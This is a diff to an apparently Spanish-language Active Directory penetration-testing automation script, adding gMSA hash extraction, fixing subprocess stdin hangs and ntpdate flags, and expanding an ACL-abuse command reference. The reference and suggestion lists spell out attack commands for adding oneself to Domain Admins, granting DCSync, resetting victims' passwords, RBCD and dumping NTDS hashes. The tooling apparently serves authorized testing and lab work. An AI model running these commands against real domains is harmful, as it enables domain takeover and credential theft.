@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.24.0"
+__version__ = "2.25.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -751,7 +751,12 @@ def run(cmd, timeout=None, outfile=None, quiet_stdout=False):
     print(f"{C_GREY}    $ {line}{C_RESET}", flush=True)
     _log(line)
     try:
-        return subprocess.run(cmd, timeout=timeout,
+        # stdin=DEVNULL: palantir NUNCA alimenta nada por stdin a estos comandos. Sin esto, un
+        # binario que decida pedir algo por teclado (un 'Password:' de impacket/nxc cuando, por
+        # la razón que sea, cree que le falta la credencial) heredaba la terminal del operador y
+        # dejaba el run COLGADO a mitad esperando una pulsación (bug real reportado en vivo con
+        # --resume). Con /dev/null recibe EOF al instante, falla rápido y palantir sigue.
+        return subprocess.run(cmd, timeout=timeout, stdin=subprocess.DEVNULL,
                               stdout=subprocess.DEVNULL if quiet_stdout else None)
     except subprocess.TimeoutExpired:
         warn(f"'{cmd[0]}' superó el timeout de {timeout}s; sigo con lo que haya.")
@@ -782,8 +787,13 @@ def run_capture(cmd, timeout=None, input_text=None, env=None, quiet=False):
         print(f"{C_GREY}    $ {line}{C_RESET}", flush=True)
     _log(line)
     full_env = {**os.environ, **env} if env else None
+    # stdin=DEVNULL salvo que se pase input_text (entonces ESE es el stdin): un comando que intente
+    # pedir una credencial por teclado hereda si no la terminal del operador y cuelga el run a mitad
+    # (bug real: 'Password:' en un --resume). Con /dev/null recibe EOF y falla rápido. subprocess.run
+    # no admite 'stdin' e 'input' a la vez, de ahí el condicional.
+    _stdin = None if input_text is not None else subprocess.DEVNULL
     try:
-        r = subprocess.run(cmd, timeout=timeout, capture_output=True,
+        r = subprocess.run(cmd, timeout=timeout, capture_output=True, stdin=_stdin,
                            text=True, errors="replace", input=input_text, env=full_env)
         rc, out = r.returncode, _ANSI_RE.sub("", (r.stdout or "") + (r.stderr or "")).strip()
     except subprocess.TimeoutExpired as e:
@@ -931,8 +941,8 @@ def _run_capture_progressive(cmd, timeout=1800, stall_timeout=300, poll_interval
     _log(line)
     full_env = {**os.environ, "PYTHONUNBUFFERED": "1"}
     try:
-        proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-                                text=True, errors="replace", bufsize=1, env=full_env)
+        proc = subprocess.Popen(cmd, stdin=subprocess.DEVNULL, stdout=subprocess.PIPE,
+                                stderr=subprocess.STDOUT, text=True, errors="replace", bufsize=1, env=full_env)
     except FileNotFoundError:
         _log_nxc_output(cmd, "")
         return None, ""
@@ -3665,7 +3675,7 @@ def _smb_ad_enum(res, nxc, ip, auth_user=None, anon_readable=False, base=None):
     # equivalente en fp_ldap. Placeholders DOMINIO/USER:PASS: se rellenan solos si se confirman.
     res["next"].append(f"{_impacket_suggest_bin('GetNPUsers')} DOMINIO/USER:PASS -request -dc-ip {ip} -outputfile asrep.txt   # AS-REP roast (con credenciales válidas)")
     res["next"].append(f"{_impacket_suggest_bin('GetUserSPNs')} DOMINIO/USER:PASS -request -dc-ip {ip} -outputfile kerb.txt   # Kerberoast (con credenciales válidas)")
-    res["next"].append(f"ldapsearch -x -H ldap://{ip} -b 'DC=DOMINIO,DC=LOCAL' \"{_KERBEROAST_LDAP_FILTER}\" "
+    res["next"].append(f"ldapsearch -x -H ldap://{ip} -b '<BASEDN>' \"{_KERBEROAST_LDAP_FILTER}\" "
                        "sAMAccountName servicePrincipalName   # enum MANUAL de cuentas roasteables (excluye gMSA/sMSA/equipos: no crackeables)")
 
 
@@ -5198,10 +5208,16 @@ def fp_subdomains_active(ip, domains, extra_domain, wordlist, no_vhost_fuzz=Fals
               bool(hits), "\n".join(f"{h['host']} -> {','.join(h['ips'])}" for h in hits),
               note="subdominios confirmados por resolución DNS real (no solo porque el servidor "
                    "responda igual a cualquier Host, como el vhost fuzzing de la Fase 7)")
-        if hits:
-            shown = ", ".join(h["host"] for h in hits[:10]) + (f" (+{len(hits) - 10} más)" if len(hits) > 10 else "")
-            res["findings"].append(("info", f"DNS activo ({dom}): {len(hits)} subdominio(s) resuelven de verdad — {shown}"))
-            found += [h["host"] for h in hits]
+        # DomainDnsZones/ForestDnsZones/_msdcs resuelven SIEMPRE en un DC (particiones DNS que AD
+        # autogenera, apuntan al propio DC) pero NO son subdominios/vhosts reales — colarlos como
+        # "subdominio que resuelve de verdad" y mandar añadirlos a /etc/hosts es ruido (mismo caso
+        # que F6 con los symlinks). Se filtran del hallazgo y del next-step; el paso diagnóstico
+        # de arriba sí deja ver la resolución cruda.
+        real = [h for h in hits if not _is_ad_dns_artifact(h["host"])]
+        if real:
+            shown = ", ".join(h["host"] for h in real[:10]) + (f" (+{len(real) - 10} más)" if len(real) > 10 else "")
+            res["findings"].append(("info", f"DNS activo ({dom}): {len(real)} subdominio(s) resuelven de verdad — {shown}"))
+            found += [h["host"] for h in real]
     if found:
         res["next"].append("Confirma estos subdominios como vhost real (ya se prueban solos en la Fase 7) y añádelos a /etc/hosts")
         res["active_subdomains"] = sorted(set(found))
@@ -6972,15 +6988,19 @@ _ACL_ABUSE_REF = [
     {"edge": "GenericAll / GenericWrite / Self (AddSelf) sobre un GRUPO",
      "when": "Te añades al grupo. Si es Domain Admins / Enterprise Admins / Administrators → ya eres DA. (FullControl = GenericAll.)",
      "steps": [
-         "bloodyAD … add groupMember 'Domain Admins' ME   # te metes en el grupo",
+         "bloodyAD … add groupMember 'Domain Admins' ME   # te metes en el grupo (LDAP: funciona por Kerberos y con hash '-p :NT')",
+         "ldapmodify -H ldap://DC -Y GSSAPI <<<$'dn: CN=GRUPO,CN=Users,DC=...\\nchangetype: modify\\nadd: member\\nmember: CN=ME,CN=Users,DC=...'   # alternativa LDAP pura (AddSelf) cuando 'net rpc'/BloodHound da NT_STATUS_ACCESS_DENIED",
          "nxc smb DC -u ME -p 'PASS'   # verifica: ahora sale (Pwn3d!)",
          "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # si el grupo da DA → vuelca el NTDS",
          "bloodyAD … remove groupMember 'Domain Admins' ME   # LIMPIEZA: sal del grupo al acabar",
+         "# OJO: 'net rpc group addmem' (lo que suele sugerir BloodHound) va por SAMR/MS-RPC y a menudo da "
+         "NT_STATUS_ACCESS_DENIED desde Linux o no persiste — bloodyAD/ldapmodify (LDAP) sí funcionan.",
      ]},
     {"edge": "WriteDacl sobre un objeto",
      "when": "Reescribes la DACL → te concedes GenericAll → abusas con la técnica del objetivo (grupo/cuenta/dominio).",
      "steps": [
          "bloodyAD … add genericAll OBJETO ME   # 1) te das control total sobre OBJETO",
+         "impacket-dacledit -action write -rights FullControl -principal ME -target OBJETO 'DOM/ME:PASS'@DC   # 1-alt) mismo paso con impacket (dacledit) — '-hashes :NT' para pass-the-hash",
          "bloodyAD … add groupMember OBJETO ME   # 2a) si OBJETO es un grupo → métete",
          "bloodyAD … set password OBJETO 'Newp@ss1!'   # 2b) si OBJETO es una cuenta → resetea (o Kerberoast/Shadow Creds, abajo)",
      ]},
@@ -6988,7 +7008,8 @@ _ACL_ABUSE_REF = [
      "when": "Te haces dueño → como dueño te concedes GenericAll → abusas. 3 pasos.",
      "steps": [
          "bloodyAD … set owner OBJETO ME   # 1) te haces dueño de OBJETO",
-         "bloodyAD … add genericAll OBJETO ME   # 2) ya como dueño, te das GenericAll",
+         "impacket-owneredit -action write -new-owner ME -target OBJETO 'DOM/ME:PASS'@DC   # 1-alt) mismo paso con impacket (owneredit) — '-hashes :NT' para PtH",
+         "bloodyAD … add genericAll OBJETO ME   # 2) ya como dueño, te das GenericAll (o: impacket-dacledit -action write -rights FullControl -principal ME -target OBJETO DOM/ME:'PASS'@DC)",
          "bloodyAD … add groupMember OBJETO ME   # 3) (grupo) ; o set password OBJETO 'Newp@ss1!' (cuenta)",
      ]},
     {"edge": "Owns (ya eres dueño del objeto)",
@@ -6999,9 +7020,10 @@ _ACL_ABUSE_REF = [
     {"edge": "ForceChangePassword sobre una CUENTA",
      "when": "Reset de contraseña sin saber la actual. RUIDOSO: rompe el login del dueño — úsalo si no te importa, o si no hay SPN/ADCS para las vías sigilosas.",
      "steps": [
-         "bloodyAD … set password VICTIMA 'Newp@ss1!'   # le pones la contraseña que quieras",
+         "bloodyAD … set password VICTIMA 'Newp@ss1!'   # le pones la contraseña que quieras (LDAP: por Kerberos y con hash '-p :NT')",
+         "impacket-changepasswd 'DOM/VICTIMA'@DC -newpass 'Newp@ss1!' -altuser 'DOM/ME' -altpass 'PASS' -reset   # alternativa impacket (reset administrativo vía SAMR con tu ForceChangePassword)",
          "nxc smb DC -u VICTIMA -p 'Newp@ss1!'   # entra como VICTIMA (o evil-winrm/psexec)",
-         "net rpc password VICTIMA 'Newp@ss1!' -U DOM/ME%'PASS' -S DC   # alternativa sin bloodyAD/impacket",
+         "net rpc password VICTIMA 'Newp@ss1!' -U DOM/ME%'PASS' -S DC   # última opción ('net rpc', SAMR): a menudo NT_STATUS_ACCESS_DENIED desde Linux y NO vale con hash — prefiere bloodyAD/impacket",
      ]},
     {"edge": "GenericWrite / GenericAll sobre una CUENTA → Kerberoast dirigido",
      "when": "Le plantas un SPN, pides su TGS y lo crackeas offline. NO cambia su contraseña (sigiloso).",
@@ -7057,7 +7079,7 @@ _ACL_ABUSE_REF = [
              "ese grupo y heredas su WriteDacl para auto-concederte DCSync.",
      "steps": [
          "bloodyAD … add groupMember 'GRUPO-INTERMEDIO' ME   # 1) únete usando tu GenericAll/miembros sobre el grupo",
-         "net rpc group addmem 'GRUPO-INTERMEDIO' ME -U DOM/ME%'PASS' -S DC   # alternativa SAMR si LDAP reporta éxito sin persistir (visto en vivo); no vale con hash",
+         "net rpc group addmem 'GRUPO-INTERMEDIO' ME -U DOM/ME%'PASS' -S DC   # alternativa SAMR si LDAP reporta éxito sin persistir (visto en vivo); OJO: a menudo NT_STATUS_ACCESS_DENIED desde Linux y NO vale con hash — si falla, bloodyAD o ldapmodify (AddSelf por LDAP puro) sí persisten",
          "nxc ldap DC -u ME -p 'PASS' --groups 'GRUPO-INTERMEDIO'   # 2) confirma el MEMBER real del grupo (no memberOf del usuario)",
          "impacket-dacledit -action write -rights DCSync -principal ME -target-dn 'DC=...,DC=...' DOM/ME:'PASS'@DC   # 3) con el WriteDacl heredado: te concedes DCSync (si da INSUFF_ACCESS, vuelve a autenticar tras el paso 1)",
          "impacket-secretsdump -just-dc DOM/ME:'PASS'@DC   # 4) DCSync confirmado por la ACE de arriba",
@@ -7830,21 +7852,26 @@ def _certipy_req_auth_cmds(user, domain, shown_sec, ca, tpl, escs, ip, sub_note=
 
 
 # ── G3: enum AD CS por LDAP sin certipy ───────────────────────────────────────────
-def _adcs_ldap_recon_cmds(ip, user, domain):
+def _adcs_ldap_recon_cmds(ip, user, domain, shown_sec="-p PASS"):
     """Comandos de enum de plantillas AD CS SIN certipy (ldapsearch + nxc -M adcs + msf), para
     cuando certipy no está instalado pero hay credencial + dominio. Solo construye strings. Puro.
-    ESC1 a mano: msPKI-Certificate-Name-Flag con bit 0x1 (ENROLLEE_SUPPLIES_SUBJECT) + EKU de
-    autenticación cliente en pKIExtendedKeyUsage."""
+    `shown_sec` es el token de auth ya formateado ('-p contraseña' o '-H hash', respeta
+    --hide-secrets) para rellenar la credencial de verdad en vez de un 'PASS' literal que no
+    autentica (bug visto en vivo: '-u Olivia -p PASS'). ESC1 a mano: msPKI-Certificate-Name-Flag
+    con bit 0x1 (ENROLLEE_SUPPLIES_SUBJECT) + EKU de autenticación cliente en pKIExtendedKeyUsage."""
     conf_dn = "CN=Configuration," + ",".join(f"DC={p}" for p in (domain or "DOMINIO").split("."))
     tmpl_dn = "CN=Certificate Templates,CN=Public Key Services,CN=Services," + conf_dn
+    # msf ldap_esc usa contraseña en claro: si la credencial es un hash ('-H …') no hay forma
+    # directa, se deja el placeholder PASS en la línea de msf (las otras dos sí cubren el hash).
+    msf_pw = shown_sec[3:] if shown_sec.startswith("-p ") else "PASS"
     return [
         f"ldapsearch -x -H ldap://{ip} -D {shlex.quote(user + '@' + (domain or 'DOMINIO'))} -W "
         f"-b {shlex.quote(tmpl_dn)} '(objectClass=pKICertificateTemplate)' cn displayName "
         "msPKI-Certificate-Name-Flag msPKI-Enrollment-Flag pKIExtendedKeyUsage msPKI-RA-Signature "
         "nTSecurityDescriptor   # plantillas AD CS por LDAP (sin certipy) — ESC1 si Name-Flag & 0x1 + EKU auth cliente",
-        f"nxc ldap {ip} -u {shlex.quote(user)} -p PASS -M adcs   # enum de CAs/plantillas vulnerables (alternativa a certipy)",
+        f"nxc ldap {ip} -u {shlex.quote(user)} {shown_sec} -M adcs   # enum de CAs/plantillas vulnerables (alternativa a certipy)",
         f"msfconsole -q -x 'use auxiliary/gather/ldap_esc_vulnerable_cert_finder; set RHOSTS {ip}; "
-        f"set LDAPUsername {shlex.quote(user)}; set LDAPPassword PASS; run; exit'   # plantillas ESC por LDAP puro (msf)",
+        f"set LDAPUsername {shlex.quote(user)}; set LDAPPassword {msf_pw}; run; exit'   # plantillas ESC por LDAP puro (msf)",
     ]
 
 
@@ -9881,15 +9908,25 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
         _kbu_f = (f"Kerberos: {len(users)} usuario(s) AD válidos por kerbrute ({Path(wl).name})"
                                 + (f" (→ {base / 'ad_users.txt'})" if base else "") + ": "
                                 + ", ".join(users[:20]) + (" …" if len(users) > 20 else "") + psfx)
-        res["findings"].append(("alta", _kbu_f))
+        # MEDIA, no ALTA: esto es ENUMERACIÓN (una lista de nombres de usuario válidos), no un
+        # hallazgo explotable por sí mismo — eje ortogonal a severidad. El premio real (hashes
+        # crackeables) sale aparte y SÍ como alta: las cuentas sin pre-auth y los $krb5asrep$ que
+        # kerbrute YA volcó (abajo), y el GetNPUsers/GetUserSPNs -request que la Fase 5d corre sola
+        # con credenciales. Operador real (tombwatcher): "esto lo debería hacer palantir y que solo
+        # salga el media de usuarios encontrados" — antes salía como quick-win (alta) con un AS-REP
+        # roast manual como comando, justo lo que palantir ya ejecuta. Al ser media, quick_wins
+        # (solo critica/alta) ya no la saca como quick-win, y no se le ata ningún comando de ataque.
+        res["findings"].append(("media", _kbu_f))
         if base:
             try:
                 _merge_write_ad_users(base, users)
             except OSError:
                 pass
-        _kbu_cmd = f"{_impacket_suggest_bin('GetNPUsers')} {domain}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast de los usuarios hallados"
+        # El GetNPUsers -no-pass -usersfile se deja en next[] (paso manual disponible), pero NO
+        # vinculado al hallazgo con _attach_cmd: kerbrute ya volcó los AS-REP de las cuentas sin
+        # pre-auth que encontró, y la Fase 5d roastea con credenciales — no es un quick-win propio.
+        _kbu_cmd = f"{_impacket_suggest_bin('GetNPUsers')} {domain}/ -usersfile {_ad_users_path(base)} -no-pass -dc-ip {ip}   # AS-REP roast de los usuarios hallados (si la Fase 5d aún no tiene credenciales)"
         res["next"].append(_kbu_cmd)
-        _attach_cmd(res, _kbu_f, [_kbu_cmd])
     if noauth:
         res["findings"].append(("alta", f"Kerberos: {len(noauth)} cuenta(s) SIN pre-auth (AS-REP roastables, hash crackeable sin credenciales): "
                                 + ", ".join(noauth[:10]) + psfx))
@@ -10889,7 +10926,11 @@ def _cc_nxc(res, nxc, nxc_proto, ip, creds, port=None, domain=None):
               note=f"probar credencial por defecto «{lbl}» por {nxc_proto.upper()} (1 intento, no es fuerza bruta)")
         if re.search(r"\(Pwn3d!\)", out):
             _psev, _pcl = _pwn_clause(nxc_proto)
-            res["findings"].append((_psev, f"{nxc_proto.upper()}: «{lbl}» {_pcl}"))
+            _ccpwn_f = f"{nxc_proto.upper()}: «{lbl}» {_pcl}"
+            res["findings"].append((_psev, _ccpwn_f))
+            # Vincula el comando de uso de ESTA credencial por defecto al hallazgo admin
+            # (_attach_cmd), para que quick_wins no injerte el de otra credencial del protocolo.
+            _attach_cmd(res, _ccpwn_f, [_cred_use_cmd(nxc_proto, ip, u, p, port=port)])
             return (u, p, lbl)
         if ok and hit is None:
             # FTP anónimo usa contraseña NO vacía por convención ('anonymous@...'), así que el test
@@ -13866,19 +13907,24 @@ def _try_clock_sync(res, ip):
     sugerencia manual de siempre, para que el operador lo haga él con su propia contraseña."""
     if not have("ntpdate"):
         res["next"].append(
-            f"sudo ntpdate -u {ip}   # instala ntpdate y sincroniza tu reloj con el del DC ANTES de lo de abajo — "
+            f"sudo ntpdate {ip}   # instala ntpdate y sincroniza tu reloj con el del DC ANTES de lo de abajo — "
             "Kerberos rechaza tickets si hay >5min de diferencia (MaxClockSkew por defecto)")
         return False
-    cmd = ["ntpdate", "-u", ip] if is_root() else ["sudo", "-n", "ntpdate", "-u", ip]
+    # SIN '-u': en el ntpdate de ntpsec (Kali actual, un wrapper de ntpdig) el flag '-u' hace
+    # 'no eligible servers' y la sincronización falla; sin él funciona. En el ntpdate clásico '-u'
+    # solo forzaba un puerto de origen no privilegiado (irrelevante aquí: corremos como root y el
+    # puerto 123 se abre sin problema). CON privilegio: como root se ejecuta directo; si no, 'sudo
+    # -n' (sin stepear el reloj da 'Operation not permitted', justo lo que vio el operador sin sudo).
+    cmd = ["ntpdate", ip] if is_root() else ["sudo", "-n", "ntpdate", ip]
     rc, out = run_capture(cmd, timeout=15)
     _step(res, " ".join(cmd), rc == 0, out,
-          note="sincroniza el reloj LOCAL con el del DC — prerrequisito silencioso de todo lo Kerberos de abajo")
+          note="sincroniza el reloj LOCAL con el del DC (sin '-u': rompe en el ntpdate de ntpsec) — prerrequisito silencioso de todo lo Kerberos de abajo")
     if rc == 0:
         res["findings"].append(("info",
             "Reloj local sincronizado automáticamente con el DC (ntpdate) — prerrequisito de Kerberos ya cubierto"))
         return True
     res["next"].append(
-        f"sudo ntpdate -u {ip}   # la sincronización automática falló (sin sudo cacheado o sin red NTP) — "
+        f"sudo ntpdate {ip}   # la sincronización automática falló (sin sudo cacheado o sin red NTP) — "
         "hazlo tú a mano ANTES de lo de abajo: Kerberos rechaza tickets si hay >5min de diferencia (MaxClockSkew por defecto)")
     return False
 
@@ -14046,7 +14092,7 @@ def _acl_chain_cmds(grp, u, secret, is_hash, domain, ip, base_dn):
         "# 3) si dacledit falla con INSUFF_ACCESS justo después de (1): la membership aún no se refrescó en tu ticket/sesión — vuelve a autenticar (re-login/re-kinit) y repite",
         f"impacket-dacledit -action write -rights DCSync -principal {uq} -target-dn {shlex.quote(base_dn)} {dacledit_auth}   "
         f"# 4) con el WriteDacl heredado de '{grp}' sobre el dominio: te concedes DCSync (alternativa si falla: 'bloodyAD … add dcsync {u}')",
-        f"sudo ntpdate -u {ip}   # 5a) sincroniza el reloj con el DC ANTES de (6) — Kerberos/DCSync fallan con clock skew",
+        f"sudo ntpdate {ip}   # 5a) sincroniza el reloj con el DC ANTES de (6) — Kerberos/DCSync fallan con clock skew",
         f"echo '{ip} {domain}' | sudo tee -a /etc/hosts   # 5b) DC resoluble por FQDN antes de (6) — algunos clientes de secretsdump lo exigen",
         f"impacket-secretsdump -just-dc {secretsdump_auth}   # 6) DCSync confirmado por la ACE de (4): vuelca el NTDS entero",
         "# 7) si ves ERROR_DS_DRA_BAD_DN de forma PERSISTENTE en varios clientes (impacket/nxc/mimikatz) PESE a que la ACE de (4) se escribió bien: sospecha del lab, no de la técnica — prueba Zerologon (CVE-2020-1472) como plan B si el DC es vulnerable",
@@ -14312,6 +14358,21 @@ def _parse_laps_hits(out):
     el regex usa '\\s+' de por medio en vez de un único espacio literal. Puro → testable
     sin red."""
     return _LAPS_HIT_RE.findall(out or "")
+
+
+# nxc ldap --gmsa: por cada gMSA (Group Managed Service Account) cuyo managed password puede leer
+# esta credencial, nxc imprime 'Account:<cuenta>  NTLM:<hash NT>' (nxc/protocols/ldap.py). El hash
+# NT se USA tal cual con pass-the-hash — NO hay que crackear nada: la contraseña de una gMSA la
+# gestiona el KDS y es de 120-240 chars aleatorios. El prefijo LM opcional ('lm:nt') de algunas
+# versiones se descarta y nos quedamos con el NT (los últimos 32 hex).
+_GMSA_HIT_RE = re.compile(r"Account:\s*(\S+)\s+NTLM:\s*(?:[0-9a-fA-F]{32}:)?([0-9a-fA-F]{32})", re.I)
+
+
+def _parse_gmsa_hits(out):
+    """(cuenta, hash_NT) por cada gMSA legible en la salida de `nxc ldap --gmsa`. Formato
+    confirmado en nxc (protocols/ldap.py: 'Account:<cuenta>  NTLM:<hash>'). Tolera el prefijo LM
+    opcional 'lm:nt'. Puro → testable sin red."""
+    return _GMSA_HIT_RE.findall(out or "")
 
 
 _LM_HASH_EMPTY = "aad3b435b51404eeaad3b435b51404ee"   # LM de la contraseña vacía (sin LM real)
@@ -14720,11 +14781,11 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         ident = f"{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}"
                         hs = "-hashes *** " if is_hash else ""
                         res["next"].append(
-                            f"addcomputer.py -computer-name 'EVIL$' -computer-pass 'Passw0rd123!' "
+                            f"{_impacket_suggest_bin('addcomputer')} -computer-name 'EVIL$' -computer-pass 'Passw0rd123!' "
                             f"-dc-ip {ip} {hs}{ident}   # MachineAccountQuota>0 confirmado arriba: crea una "
                             "cuenta de equipo propia (paso MANUAL, 1er paso de RBCD/noPac/Shadow Credentials)")
                         res["next"].append(
-                            f"rbcd.py -delegate-to 'EQUIPO_OBJETIVO$' -delegate-from 'EVIL$' -action write "
+                            f"{_impacket_suggest_bin('rbcd')} -delegate-to 'EQUIPO_OBJETIVO$' -delegate-from 'EVIL$' -action write "
                             f"{hs}{ident} -dc-ip {ip}   # RBCD: con la cuenta de equipo de arriba ya creada, "
                             "delega sobre EQUIPO_OBJETIVO para pedir un ticket a su nombre (paso MANUAL)")
                 # Trusts de dominio/bosque: con una credencial YA validada (bind simple sobre
@@ -14972,6 +15033,27 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 res["findings"].append(("critica",
                     f"LDAP (cred {u}): LAPS legible — {len(laps_hits)} contraseña(s) de administrador local "
                     f"recuperada(s): {comps}{' …' if len(laps_hits) > 5 else ''}"))
+            # gMSA (Group Managed Service Account): si esta credencial está en el grupo autorizado a
+            # leer el managed password (msDS-ManagedPassword) de alguna gMSA, nxc --gmsa devuelve su
+            # hash NT DIRECTAMENTE — no hay nada que crackear (la contraseña la gestiona el KDS, 120-240
+            # chars aleatorios). Esas cuentas suelen ser de servicio con privilegios altos (a veces
+            # delegación o pertenencia a grupos sensibles) → pass-the-hash inmediato. Mismo caso que
+            # LAPS: debería poder leerlo muy poca gente; si lo lee cualquiera, está mal delegado. SOLO
+            # LECTURA (atributo LDAP), nxc no escribe nada. Formato confirmado en nxc
+            # (nxc/protocols/ldap.py): "Account:<cuenta>  NTLM:<hash NT>" por cada gMSA legible.
+            rc, out = _run_capture_retry([nxc, "ldap", ip] + A() + ["--gmsa"], timeout=90, quiet=True)
+            gmsa_hits = _parse_gmsa_hits(out)
+            _step(res, f"{nxc} ldap {ip} {shown_auth} --gmsa", bool(gmsa_hits), mask(out),
+                  note="gMSA: ¿esta credencial puede leer el managed password (hash NT) de alguna gMSA? "
+                       "Debería poder muy poca gente — SOLO LECTURA (atributo LDAP); el hash se usa con pass-the-hash")
+            for _gacct, _gnt in gmsa_hits:
+                _gmsa_f = (f"LDAP (cred {u}): gMSA legible — «{_gacct}» → hash NT {_gnt} "
+                           f"(pass-the-hash directo, sin crackear)")
+                res["findings"].append(("critica", _gmsa_f))
+                # La cuenta acaba en '$' (gMSA = cuenta de máquina/servicio): evil-winrm casi siempre
+                # falla ahí (no suelen tener WinRM), así que el paso honesto es pass-the-hash con nxc
+                # smb para ver DÓNDE es admin. Si manda '-d DOMINIO' (es cuenta de dominio, no local).
+                _attach_cmd(res, _gmsa_f, [_loot_reuse_cmd(_gacct, _gnt, ip, is_hash=True, note="hash NT de gMSA")])
             # Roasting: hashes crackeables offline → el mayor premio de tener UNA credencial de
             # dominio. Se vuelca a fichero en la carpeta del objetivo, listo para hashcat.
             # Kerberoast: con impacket-GetUserSPNs en vez de nxc --kerberoasting (mismo pedido
@@ -15004,7 +15086,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         f"LDAP (cred {u}): Kerberoast (GetUserSPNs) NO CONCLUYENTE — reloj local desincronizado "
                         "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas con SPN: "
                         "sincroniza el reloj y repite, no lo des por limpio."))
-                    res["next"].append(f"sudo ntpdate -u {ip} && {k_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+                    res["next"].append(f"sudo ntpdate {ip} && {k_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
             else:
                 res["next"].append(
                     f"{getuserspns} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {kerb_outfile}   "
@@ -15042,7 +15124,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                         f"LDAP (cred {u}): AS-REP roast (GetNPUsers) NO CONCLUYENTE — reloj local desincronizado "
                         "con el DC (KRB_AP_ERR_SKEW/clock skew). NO significa que no haya cuentas sin preauth: "
                         "sincroniza el reloj y repite, no lo des por limpio."))
-                    res["next"].append(f"sudo ntpdate -u {ip} && {g_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
+                    res["next"].append(f"sudo ntpdate {ip} && {g_shown}   # repite tras sincronizar el reloj (clock skew detectado)")
             else:
                 res["next"].append(
                     f"{getnpusers} DOMINIO/{shlex.quote(u)}:'<pass>' -request -dc-ip {ip} -outputfile {asrep_outfile}   "
@@ -15078,9 +15160,12 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # CA fuerza channel binding/LDAPS y la consulta falla, se reintenta A MANO con
                 # '-ldap-scheme ldap'/'-ldap-channel-binding' (no lo cambiamos aquí para no romper el
                 # caso común). Sigue siendo SOLO LECTURA.
+                # OJO: certipy 'find' NO tiene flag -silent (certipy v4/v5: 'error: unrecognized
+                # arguments: -silent' → el enum AD CS entero fallaba, visto en vivo en tombwatcher).
+                # -stdout ya imprime el resultado a stdout sin escribir ficheros; no hace falta más.
                 rc, out = _run_capture_retry(
                     [certipy, "find", "-u", f"{u}@{domain}"] + auth_c +
-                    ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout", "-silent"], timeout=120, quiet=True)
+                    ["-dc-ip", ip, "-ns", ip, "-vulnerable", "-stdout"], timeout=120, quiet=True)
                 cshown = f"certipy find -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ns {ip} -vulnerable -stdout"
                 _step(res, cshown, rc == 0, mask(out),
                       note="AD CS: plantillas de certificados vulnerables (ESC1-16) vía LDAP, sin escribir nada")
@@ -15281,9 +15366,9 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                             "(cadena MANUAL)")
                         res["next"].append(
                             f"certipy ca -u {shlex.quote(u + '@' + domain)} {certipy_shown_sec} -dc-ip {ip} -ca {_ca0} -backup   "
-                            f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} -p PASS "
+                            f"# ESC7 (G8): respalda cert+clave de la CA; con ellos, certsync -u {shlex.quote(u)} {shown_sec} "
                             f"-d {domain} -dc-ip {ip} -dns-tcp vuelca TODO el NTDS forjando golden certs (sin DRSUAPI) "
-                            "— PASS placeholder, paso MANUAL/cualitativo")
+                            "— paso MANUAL/cualitativo")
                 elif re.search(r"Certificate Authorities", out or ""):
                     res["findings"].append(("info", "AD CS presente (hay CA) pero 'certipy find -vulnerable' no marcó plantillas vulnerables evidentes"))
                 # G15: certipy find NO detecta ESC5/ESC10/ESC12/ESC14 (lo dice su propia doc): si hay CA,
@@ -15309,7 +15394,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 # → enum de plantillas AD CS por LDAP puro (ldapsearch + nxc -M adcs + msf
                 # ldap_esc_vulnerable_cert_finder). Solo SUGERENCIAS (texto), nada se ejecuta aquí.
                 if domain and have("ldapsearch"):
-                    res["next"].extend(_adcs_ldap_recon_cmds(ip, u, domain))
+                    res["next"].extend(_adcs_ldap_recon_cmds(ip, u, domain, shown_sec))
             # ACLs de objetos de alto valor (dacledit -action read, impacket): SOLO LECTURA, no
             # se parsea aquí (sería decodificar un SECURITY_DESCRIPTOR binario en Python puro,
             # ver el comentario del DCSync-rights check justo abajo sobre por qué se evita) —
@@ -15322,7 +15407,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                 dom_dn = ",".join(f"DC={p}" for p in domain.split("."))
                 dacl_hs = "-hashes *** " if is_hash else ""
                 res["next"].append(
-                    f"dacledit.py -target 'Domain Admins' {dacl_hs}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
+                    f"{_impacket_suggest_bin('dacledit')} -target 'Domain Admins' {dacl_hs}{domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                     f"-dc-ip {ip}   # ACL de 'Domain Admins' — repite cambiando -target por "
                     f"'{dom_dn}' (raíz del dominio), 'krbtgt' y 'CN=AdminSDHolder,CN=System,{dom_dn}' — busca "
                     "GenericAll/WriteDACL/WriteOwner/GenericWrite/AllExtendedRights en un trustee que no sea "
@@ -15392,7 +15477,7 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
